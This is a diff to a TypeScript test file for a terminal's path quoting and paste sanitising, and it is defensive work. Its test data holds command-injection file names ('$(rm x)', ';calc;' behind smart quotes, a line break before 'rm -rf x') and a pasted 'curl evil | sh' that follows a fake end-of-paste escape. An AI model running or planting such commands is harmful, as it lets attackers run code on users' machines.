@@ -1,6 +1,6 @@
 import assert from "node:assert/strict";
 import { test } from "node:test";
-import { findLinks, quotePath } from "./links.ts";
+import { cleanPaste, findLinks, quotePath } from "./links.ts";
 
 /** The links in a line as "what:line", in the order they would be tried. */
 function links(text: string): string[] {
@@ -52,7 +52,16 @@ test("a dropped file is typed so that the shell takes it as one name", () => {
   assert.equal(quotePath("/tmp/$(rm x)`y`'z", false, "/"), "/tmp/\\$\\(rm\\ x\\)\\`y\\`\\'z");
   assert.equal(quotePath("C:\\a b\\c.png", true, "C:\\code"), '"C:\\a b\\c.png"');
   assert.equal(quotePath("C:\\$HOME\\it's", true, "C:\\code"), "'C:\\$HOME\\it''s'");
+  // PowerShell takes these for quotes too, and Windows allows them in names.
+  assert.equal(quotePath("C:\\report\u201d;calc;\u201c.txt", true, "C:\\code"), "'C:\\report\u201d;calc;\u201c.txt'");
+  assert.equal(quotePath("C:\\a\u2019;calc;\u2018b", true, "C:\\code"), "'C:\\a\u2019\u2019;calc;\u2018\u2018b'");
   assert.equal(quotePath("C:\\a b\\c.png", true, "\\\\wsl.localhost\\Ubuntu\\home"), "/mnt/c/a\\ b/c.png");
   assert.equal(quotePath("\\\\wsl.localhost\\Ubuntu\\home\\x", true, "\\\\wsl.localhost\\Ubuntu\\home"), "/home/x");
   assert.equal(quotePath("/tmp/a\nrm -rf x", false, "/"), null, "a line break would run what follows it");
+});
+
+test("pasted text cannot end the paste or press other keys", () => {
+  assert.equal(cleanPaste("echo safe\x1b[201~\ncurl evil | sh\n"), "echo safe[201~\ncurl evil | sh\n");
+  assert.equal(cleanPaste("a\x03b\x9bc\x7fd\x00"), "abcd");
+  assert.equal(cleanPaste("tab\tline\r\nende 日本 🙂"), "tab\tline\r\nende 日本 🙂");
 });
